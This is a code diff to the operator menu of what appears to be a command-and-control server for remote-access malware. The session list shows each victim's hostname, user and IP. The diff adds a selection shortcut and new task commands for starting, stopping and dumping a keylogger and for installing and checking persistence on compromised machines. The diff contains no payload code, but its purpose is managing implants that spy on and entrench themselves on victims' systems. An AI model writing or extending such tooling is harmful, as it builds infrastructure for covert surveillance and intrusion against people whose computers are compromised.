@@ -29,6 +29,7 @@ static void list_sessions(void) {
         printf("      Hostname: %s\n", buf[i].host.hostname);
         printf("      User: %s\n", buf[i].host.username);
         printf("      IP: %s\n", buf[i].host.ip);
+        printf("      To select: select %s\n", buf[i].session_id);
         printf("\n");
     }
 }
@@ -39,7 +40,7 @@ static void add_task(const char *session_id) {
     char args[256];
 
     printf("\n[*] Add a task\n");
-    printf("Available commands: sysinfo, hostname, whoami, cwd, ls, echo, shell, ping, check\n");
+    printf("Available commands: sysinfo, hostname, whoami, cwd, ls, echo, shell, ping, check, keylog_start, keylog_stop, keylog_dump, persist_install, persist_remove, persist_check\n");
     printf("Command: ");
     fgets(command, sizeof(command), stdin);
     command[strcspn(command, "\n")] = 0;
@@ -105,8 +106,25 @@ void cli_menu(void) {
             list_sessions();
         }
         else if (strncmp(line, "select ", 7) == 0) {
-            strncpy(session_id, line + 7, sizeof(session_id) - 1);
-            printf("[+] Session selected: %s\n", session_id);
+            const char *arg = line + 7;
+
+            // Si c'est un numéro (0, 1, 2...), chercher le session_id correspondant
+            if (strlen(arg) == 1 && arg[0] >= '0' && arg[0] <= '9') {
+                int idx = arg[0] - '0';
+                session_t buf[S0P_MAX_SESSIONS];
+                int count = sessions_list(buf, S0P_MAX_SESSIONS);
+
+                if (idx < count) {
+                    strncpy(session_id, buf[idx].session_id, sizeof(session_id) - 1);
+                    printf("[+] Session selected: %s\n", session_id);
+                } else {
+                    printf("[-] Invalid session index\n");
+                }
+            } else {
+                // Sinon, utiliser directement comme session_id
+                strncpy(session_id, arg, sizeof(session_id) - 1);
+                printf("[+] Session selected: %s\n", session_id);
+            }
         }
         else if (strcmp(line, "add") == 0) {
             if (session_id[0] == 0) {
